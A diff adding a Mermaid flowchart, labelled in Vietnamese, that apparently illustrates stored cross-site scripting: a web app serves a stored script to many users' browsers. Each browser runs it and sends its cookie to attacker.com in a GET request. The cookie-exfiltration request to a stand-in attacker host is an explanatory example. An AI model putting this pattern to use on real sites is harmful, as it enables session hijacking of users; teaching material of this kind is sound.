@@ -1,0 +1,13 @@
+flowchart LR
+  db[("DB")] --> wa["Web App"]
+  wa -->|"HTML response"| b1["Browser của user 1"]
+  wa --> b2["Browser của user 2"]
+  wa --> bd["..."]
+  wa --> b1000["Browser của user 1000"]
+  b1 -->|"render"| r1["CHẠY SCRIPT 💀"]
+  b2 -->|"render"| r2["CHẠY SCRIPT 💀"]
+  b1000 --> r3["CHẠY SCRIPT 💀"]
+  r1 & r2 & r3 --> hub(( ))
+  hub -->|"GET http://attacker.com/?cookie=#lt;cookie của từng nạn nhân#gt;"| at["🕵️ attacker.com"]
+  classDef bad fill:#fdecea,stroke:#d9534f,color:#222
+  class r1,r2,r3,at bad
